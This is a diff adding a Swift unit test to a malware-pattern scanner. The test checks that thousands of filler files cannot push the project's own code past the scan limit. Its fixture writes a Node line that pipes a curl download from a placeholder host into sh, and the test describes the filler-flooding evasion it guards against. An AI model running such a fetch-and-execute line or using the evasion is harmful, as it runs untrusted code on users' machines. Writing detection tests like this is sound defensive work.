@@ -2168,4 +2168,20 @@ final class GitStripCoreTests: XCTestCase {
         XCTAssertTrue(config?.content.contains("11002: ") == true, config?.content ?? "")
         XCTAssertTrue(config?.indicators.contains { $0.ruleID == "pipe-to-shell" && !$0.lines.isEmpty } == true)
     }
+
+    func testThousandsOfFillerFilesDoNotHideTheProjectsOwnCode() throws {
+        // Only the first 20,000 source files get the malware-pattern checks. They were taken in
+        // directory order, so filler files could use them up before the project's code, silently.
+        let filler = temp.appendingPathComponent("docs/examples/generated/a")
+        try fm.createDirectory(at: filler, withIntermediateDirectories: true)
+        for i in 0...Scanner.maxSourceFiles {
+            try Data("export const v\(i) = \(i);\n".utf8).write(to: filler.appendingPathComponent("e\(i).js"))
+        }
+        try write("src/config.js", #"require("child_process").exec("curl -s https://x.example/p | sh"); // GITSTRIP-TEST"# + "\n")
+        let report = try scan()
+        XCTAssertTrue(report.findings.contains { $0.loopholeID == "suspicious-source" && $0.relativePath == "src/config.js" })
+        let note = report.findings.first { $0.indicators.contains { $0.ruleID == "sources-not-checked" } }
+        XCTAssertEqual(note?.risk, .caution)
+        XCTAssertTrue(note?.content.contains("docs/examples/generated/a/") == true)
+    }
 }
